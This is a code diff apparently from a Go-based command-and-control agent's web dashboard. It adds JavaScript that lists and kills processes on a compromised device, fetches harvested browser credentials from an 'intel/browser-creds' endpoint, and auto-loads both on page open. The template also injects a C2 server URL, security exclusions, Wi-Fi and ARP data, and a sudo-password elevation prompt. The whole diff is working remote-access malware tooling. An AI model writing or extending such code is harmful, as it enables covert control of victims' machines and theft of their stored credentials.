+  const tbody = document.getElementById('proc-table-body');
+  const qInput = document.getElementById('proc-search-input');
+  const query = (qInput ? qInput.value.toLowerCase().trim() : '');
+
+  if (!tbody) return;
+  if (!procs || procs.length === 0) {
+    tbody.innerHTML = '<tr><td colspan="6" style="color:#888; text-align:center; padding:15px;">NO MATCHING ACTIVE PROCESSES FOUND.</td></tr>';
+    return;
+  }
+
+  let html = '';
+  procs.forEach(p => {
+    const nameStr = (p.name || '').toLowerCase();
+    const pidStr = (p.pid || '').toString();
+    if (query && !nameStr.includes(query) && !pidStr.includes(query)) {
+      return;
+    }
+    const cpuStr = (p.cpu !== undefined) ? (p.cpu + '') : '0%%';
+    const memStr = p.memory || 'N/A';
+    const userStr = p.user || 'USER';
+
+    html += '<tr style="border-bottom:1px solid rgba(0,242,255,0.08); font-family:monospace;">' +
+      '<td style="padding:6px 10px; color:var(--neon-cyan); font-weight:bold;">' + p.pid + '</td>' +
+      '<td style="padding:6px 10px; color:#fff;">' + escapeHtml(p.name || 'N/A') + '</td>' +
+      '<td style="padding:6px 10px; color:var(--neon-green);">' + cpuStr + '</td>' +
+      '<td style="padding:6px 10px; color:#aaa;">' + memStr + '</td>' +
+      '<td style="padding:6px 10px; color:#888;">' + escapeHtml(userStr) + '</td>' +
+      '<td style="padding:6px 10px;"><button type="button" onclick="killProc(' + p.pid + ')" class="btn btn-small" style="border-color:var(--danger); color:var(--danger); background:rgba(255,49,49,0.1); padding:2px 8px; font-size:0.6rem; font-family:\'Orbitron\', sans-serif !important;">KILL</button></td>' +
+      '</tr>';
+  });
+
+  tbody.innerHTML = html || '<tr><td colspan="6" style="color:#888; text-align:center; padding:15px;">NO MATCHING PROCESSES.</td></tr>';
+}
+
+function killProc(pid) {
+  if (confirm('Kill process PID ' + pid + '?')) {
+    fetch(getEndpointUrl('device/kill-process?pid=' + pid))
+    .then(r => r.json())
+    .then(data => {
+      alert(data.message || 'Process signal dispatched.');
+      loadProcesses();
+    })
+    .catch(() => alert('Failed to kill process.'));
+  }
+}
+
+function loadBrowserIntel() {
+  const tbody = document.getElementById('browser-intel-body');
+  fetch(getEndpointUrl('intel/browser-creds'))
+  .then(r => r.json())
+  .then(intel => {
+    if (!tbody) return;
+    if (!intel || intel.length === 0) {
+      tbody.innerHTML = '<tr><td colspan="4" style="color:#888; text-align:center; padding:15px;">NO STORED BROWSER PROFILES DETECTED.</td></tr>';
+      return;
+    }
+    let html = '';
+    intel.forEach(b => {
+      html += '<tr style="border-bottom:1px solid rgba(0,242,255,0.08); font-family:monospace;">' +
+        '<td style="padding:8px; color:var(--neon-cyan); font-weight:bold;">' + escapeHtml(b.browser || 'Browser') + '</td>' +
+        '<td style="padding:8px; color:#fff;">' + escapeHtml(b.profile || 'Default Profile') + '</td>' +
+        '<td style="padding:8px; color:var(--neon-green);">' + escapeHtml(b.user || 'USER') + '</td>' +
+        '<td style="padding:8px; color:#aaa; font-size:0.7rem; word-break:break-all;">' + escapeHtml(b.url || b.path || 'ACTIVE_PROFILE_VAULT') + '</td>' +
+        '</tr>';
+    });
+    tbody.innerHTML = html;
+  })
+  .catch(err => {
+    if (tbody) tbody.innerHTML = '<tr><td colspan="4" style="color:var(--danger); text-align:center; padding:15px;">FAILED TO SCAN BROWSER PROFILES: ' + err + '</td></tr>';
+  });
+}
+
+function escapeHtml(str) {
+  return (str || '').replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;");
+}
+
 function elevateRootHardware() {
   const modal = document.getElementById('sudo-modal-hw');
   const input = document.getElementById('sudo-pass-hw');
@@ -4144,8 +4402,13 @@ function submitSudoPassHw() {
     });
   }
 }
+
+window.addEventListener('DOMContentLoaded', function() {
+  loadProcesses();
+  loadBrowserIntel();
+});
 </script>
 %s
 </body>
-</html>`, navHeader, deviceID, runtime.GOOS, runtime.GOARCH, telem.OSBuild, hostname, telem.CPUModel, cpuCores, telem.Uptime, telem.TotalRAM, telem.DiskTotal, telem.DiskFree, vmColor, vmDesc, goVer, username, userHome, privColor, privilegeStr, pid, exePath, wifiData, securityInfo, arpData, privTelem.UserAccounts, privTelem.SecurityExclusions, privTelem.ActiveSockets, privTelem.SystemRoutes, getLocalIP(), telem.MACAddress, telem.NetworkIfaces, c2ServerURL, renderAgentFooter())
+</html>`, navHeader, deviceID, runtime.GOOS, runtime.GOARCH, telem.OSBuild, hostname, telem.CPUModel, cpuCores, telem.Uptime, telem.TotalRAM, telem.DiskTotal, telem.DiskFree, vmColor, vmDesc, goVer, username, userHome, privColor, privilegeStr, pid, exePath, wifiData, securityInfo, arpData, sudoHwStyle, sudoHwText, privTelem.UserAccounts, privTelem.SecurityExclusions, privTelem.ActiveSockets, privTelem.SystemRoutes, getLocalIP(), telem.MACAddress, telem.NetworkIfaces, c2ServerURL, renderAgentFooter())
 }
